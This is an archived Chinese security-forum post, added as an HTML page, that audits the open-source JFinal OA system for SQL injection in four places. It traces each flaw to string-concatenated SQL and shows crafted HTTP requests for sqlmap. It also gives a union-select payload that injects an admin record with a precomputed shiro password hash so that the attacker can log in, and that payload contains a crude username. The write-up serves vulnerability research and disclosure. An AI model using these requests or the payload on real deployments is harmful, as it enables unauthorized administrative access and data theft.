@@ -1,0 +1,234 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>jfinal oa SQL注入漏洞 代码审计</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>jfinal oa SQL注入漏洞 代码审计</h1>
+
+<div class="meta">
+
+作者：fengx
+
+<br>
+
+发布时间：2023-08-09 18:20:50
+
+<br>
+
+浏览：5545
+
+&nbsp;&nbsp;
+
+评论：16
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">jfinal oa SQL注入漏洞 代码审计</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2023-08-09 18:20:50</span>
+<span class="meta_comments"><a href="articles-70079.html#comments">16</a></span>
+                        <span class="meta_author"><a href="members-profile-12090.html" title="fengx" rel="author" class="article-meta-data"><i class="fa fa-user"></i>fengx</a></span>
+                        <span class="meta_eyes">5545</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+文章写的比较潦草。可能有些地方没有讲到位，各位大佬如果有问题直接发出来。我能解答的话会回复，不能解答的问题就只能问问chatgpt了<img src="images/smilies/default/bq74.gif" smilieid="446" border="0" alt=""> <br>
+<font size="6">1、第一个</font><br>
+<font size="5">源码分析</font><br>
+漏洞代码在：\src\main\java\com\pointlion\mvc\admin\oa\workflow\model\ModelController.java<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/23080917329e720992c4c3487c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/23080917329e720992c4c3487c.jpg" class="size-full visible animated" width="480px"></a></div><br>
+前端传参name、key这两个参数。<br>
+跟进这个WorkFlowUtil.ifHaveThisFlow(key)这个方法。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/2308091732f191e6748bd5af60.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/2308091732f191e6748bd5af60.jpg" class="size-full visible animated" width="480px"></a></div><br>
+sql语句直接拼接。<br>
+根据jfinalOA全局路由配置：<br>
+\src\main\java\com\pointlion\config\routes\OARoutes.java<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/23080917327725ff829cbfdf21.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/23080917327725ff829cbfdf21.jpg" class="size-full visible animated" width="480px"></a></div><br>
+所以url为：http://localhost:8089/JFinalOA_war/admin/oa/model/save?name=1&amp;key=1<br>
+<font size="5">漏洞复现</font><br>
+数据包：<div id="code0"><pre><code>GET /JFinalOA_war/admin/oa/model/save?name=1&amp;key=1 HTTP/1.1<br>
+Host: localhost:8089<br>
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:92.0) Gecko/20100101 Firefox/92.0<br>
+Accept: application/json, text/javascript, */*; q=0.01<br>
+Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2<br>
+Accept-Encoding: gzip, deflate<br>
+Content-Type: application/json<br>
+X-Requested-With: XMLHttpRequest<br>
+Connection: close<br>
+Referer: http://localhost:8089/JFinalOA_war/admin/oa/model/getStartCustomFlowList?action=openPage<br>
+Cookie: JSESSIONID=62C98C8DD55F8A78B0B1BE27E08FECCF<br>
+Sec-Fetch-Dest: empty<br>
+Sec-Fetch-Mode: cors<br>
+Sec-Fetch-Site: same-origin</code></pre></div>直接构造的数据包。<br>
+丢进sqlmap<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/2308091732d2f8ad8470c6b014.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/2308091732d2f8ad8470c6b014.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<font size="6">2、第二个</font><br>
+<font size="5">源码分析</font><br>
+漏洞代码：\src\main\java\com\pointlion\mvc\admin\sys\dct\SysDctController.java<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/230809173221ce7270f70194c3.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/230809173221ce7270f70194c3.jpg" class="size-full visible animated" width="480px"></a></div><br>
+这两参数都有SQL注入，跟进getPage()方法<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/2308091732755266afce9797a2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/2308091732755266afce9797a2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+直接拼接sql语句。这里存在sql注入<br>
+根据路由配置，\src\main\java\com\pointlion\config\routes\SysRoutes.java<br>
+<br>
+可构造出url：<a href="https://www.t00ls.com/" target="_blank">http://127.0.0.1:8089/JFinalOA_war/admin/sys/dct/listData?pageNumber=1&amp;pageSize=10&amp;groupId=87cc10818c7645918246a81f33b69036&amp;_=1631700191765</a><br>
+<font size="5">漏洞复现</font><div id="code1"><pre><code>GET /JFinalOA_war/admin/sys/dct/listData?pageNumber=1&amp;pageSize=10&amp;groupId=87cc10818c7645918246a81f33b69036&amp;_=1631700191765 HTTP/1.1<br>
+Host: 127.0.0.1:8089<br>
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:92.0) Gecko/20100101 Firefox/92.0<br>
+Accept: application/json, text/javascript, */*; q=0.01<br>
+Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2<br>
+Accept-Encoding: gzip, deflate<br>
+Content-Type: application/json<br>
+X-Requested-With: XMLHttpRequest<br>
+Connection: close<br>
+Referer: http://127.0.0.1:8089/JFinalOA_war/admin/sys/dct/getListPage<br>
+Cookie: JSESSIONID=035591991E4A51DABE0027B1DC8A99BC<br>
+Sec-Fetch-Dest: empty<br>
+Sec-Fetch-Mode: cors<br>
+Sec-Fetch-Site: same-origin</code></pre></div>直接把数据包丢进sqlmap，可以跑出来，就不贴图了。<br>
+<br>
+前面两个都是后台的注入。<br>
+<br>
+<font size="6">3、第三个</font><br>
+<font size="5">源码分析</font><br>
+漏洞代码：\src\main\java\com\pointlion\mvc\mobile\login\MobileLoginController.java<br>
+\src\main\java\com\pointlion\mvc\admin\sys\login\LoginController.java<br>
+这两处代码都是有注入的，一个手机端的登录，一个是pc端的登录。手机端登录可能是没有写完，没有前台页面，没有验证码，可以直接丢进sqlmap。<br>
+<font size="4">1、手机端</font><br>
+首先先看手机端的代码，MobileLoginController.java<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/230809174749f3364b365f7cdf.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/230809174749f3364b365f7cdf.jpg" class="size-full visible animated" width="480px"></a></div><br>
+传入两个参数，跟进这个方法，<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/2308091747b0221e3a8bd59038.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/2308091747b0221e3a8bd59038.jpg" class="size-full visible animated" width="480px"></a></div><br>
+直接拼接sql，造成sql注入。<br>
+<font size="4">2、PC端</font><br>
+LoginController.java<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/23080918057cf418af5f012000.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/23080918057cf418af5f012000.jpg" class="size-full visible animated" width="480px"></a></div><br>
+可以看出这里是使用的shiro，看看shiro的数据操作。<br>
+根据shiro配置文件，可以看到是这个Java文件<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/2308091805d3339757f3da0bb7.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/2308091805d3339757f3da0bb7.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/230809180618ba3df6e96a6806.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/230809180618ba3df6e96a6806.jpg" class="size-full visible animated" width="480px"></a></div><br>
+跟进这个getByUsername()方法<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/23080918058e9077ec6a7f783c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/23080918058e9077ec6a7f783c.jpg" class="size-full visible animated" width="480px"></a></div><br>
+直接拼接sql语句，造成SQL注入。但这里有验证码。所以不能使用sqlmap了。<br>
+只能手工测试。或者使用直接构造sql语句登录<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/2308091805e381bc82d74ba176.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/2308091805e381bc82d74ba176.jpg" class="size-full visible animated" width="480px"></a></div><br>
+从源码中可以看到，使用的是加密字符写入数据库，写一个测试的类，类获取一个加密的密码。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2308/230809181591957142592ec189.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2308/230809181591957142592ec189.jpg" class="size-full visible animated" width="480px"></a></div><br>
+这样得到123456的加密密文：<br>
+$shiro1$SHA-256$500000$6um7T4JKLhMr73ggHlSK8Q==$tcE8OITITM/q8MTLjSVXi8QN49OLs21ngdcBPlb4rOc=<br>
+<font size="5">漏洞复现</font><br>
+<font size="4">1、手机端</font><br>
+根据源码构造请求url：<a href="https://www.t00ls.com/" target="_blank">http://127.0.0.1:8089/JFinalOA_war/mobile/login/doLogin?username=admin&amp;password=asdf</a><br>
+把这个url直接丢进sqlmap<br>
+<font size="4">2、PC端</font><br>
+url:<a href="https://www.t00ls.com/" target="_blank">http://127.0.0.1:8089/JFinalOA_war/</a><br>
+由于有验证码，所以换一种思路，我直接更改管理员的密码。<br>
+使用poc：<div id="code2"><pre><code>wocaonima' union select '7ac6e4c544634e179f78803d5ba2d0ca', 'admin', '$shiro1$SHA-256$500000$6um7T4JKLhMr73ggHlSK8Q==$tcE8OITITM/q8MTLjSVXi8QN49OLs21ngdcBPlb4rOc=', 'wocao13', '1', '1', '68b2bb2026e54c5186f75a05156abb0f', '', '<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="b78f8f8f8f8f8f8f8ff7c6c699d4d8da">[email&nbsp;protected]</a>', '123123123123131', '0', 1, '18888888888', '', '1', '2018-10-10', '2018-10-10', '-69', '', NULL, NULL, NULL, NULL, NULL, 'NULL</code></pre></div>使用这个用户名，密码为123456<br>
+可直接登录系统，录可能报500，然后再次访问<a href="https://www.t00ls.com/" target="_blank">http://127.0.0.1:8089/JFinalOA_war/</a>就是登录状态了。<br>
+<br>
+很简单的注入，在代码中非常容易发现。这个oa好像没人再用<img src="images/smilies/default/bq65.gif" smilieid="436" border="0" alt=""> <br>
+源码在这<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fgitee.com%2Fglorylion%2FJFinalOA" target="_blank">https://gitee.com/glorylion/JFinalOA</a><br>
+<br>
+TCV:0</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/20/90_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12090.html"><span>fengx</span></a><span class="posts">14篇文章</span><span class="posts">301篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
